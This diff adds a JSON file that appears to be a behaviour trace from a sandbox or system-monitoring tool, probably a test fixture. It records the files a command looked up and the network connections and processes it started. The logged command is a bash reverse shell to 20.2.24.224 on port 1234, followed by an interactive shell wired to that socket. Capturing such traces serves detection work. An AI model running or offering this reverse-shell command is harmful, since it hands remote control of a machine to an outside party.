@@ -1,0 +1,111 @@
+{
+ "successful": false,
+ "timedOut": false,
+ "metadataRequests": [
+  "/etc/ld.so.preload",
+  "/etc/ld.so.cache",
+  "/usr/lib/x86_64-linux-gnu/libc.so.6",
+  "/usr/bin/bash",
+  "/usr/lib/x86_64-linux-gnu/libtinfo.so.6.3",
+  "/usr/lib/locale/locale-archive",
+  "/usr/lib/x86_64-linux-gnu/gconv/gconv-modules.cache",
+  "/etc/nsswitch.conf",
+  "/etc/passwd"
+ ],
+ "metadataMods": [],
+ "openRead": [],
+ "openWrite": [],
+ "read": [],
+ "write": [],
+ "rename": [],
+ "delete": [],
+ "create": [],
+ "runtime": 4.02403712272644,
+ "privateHosts": [],
+ "localHosts": [],
+ "publicHosts": [
+  {
+   "addr": "20.2.24.224",
+   "port": 1234,
+   "sent": 0,
+   "recv": 0
+  }
+ ],
+ "elevatedExecs": [],
+ "lowerExecs": [
+  {
+   "cmd": "/usr/bin/bash",
+   "args": [
+    "bash",
+    "-c",
+    "bash -i >& /dev/tcp/20.2.24.224/1234 0>&1"
+   ],
+   "fds": {
+    "stdin": {
+     "fd": 0,
+     "type": "dev",
+     "path": "/dev/pts/0",
+     "read": true,
+     "write": false
+    },
+    "stdout": {
+     "fd": 1,
+     "type": "dev",
+     "path": "/dev/pts/0",
+     "read": false,
+     "write": true
+    },
+    "stderr": {
+     "fd": 2,
+     "type": "dev",
+     "path": "/dev/pts/0",
+     "read": false,
+     "write": true
+    }
+   },
+   "success": true
+  },
+  {
+   "cmd": "/usr/bin/bash",
+   "args": [
+    "bash",
+    "-i"
+   ],
+   "fds": {
+    "stdin": {
+     "fd": 0,
+     "type": "socket",
+     "conntype": "AF_INET",
+     "id": "68268",
+     "ip": "20.2.24.224",
+     "port": 1234
+    },
+    "stdout": {
+     "fd": 1,
+     "type": "socket",
+     "conntype": "AF_INET",
+     "id": "68268",
+     "ip": "20.2.24.224",
+     "port": 1234
+    },
+    "stderr": {
+     "fd": 2,
+     "type": "socket",
+     "conntype": "AF_INET",
+     "id": "68268",
+     "ip": "20.2.24.224",
+     "port": 1234
+    }
+   },
+   "success": true
+  }
+ ],
+ "ruidroot": false,
+ "euidroot": false,
+ "rgidroot": false,
+ "egidroot": false,
+ "sendToKernel": false,
+ "recvFromKernel": false,
+ "sendToProcess": false,
+ "recvFromProcess": false
+}
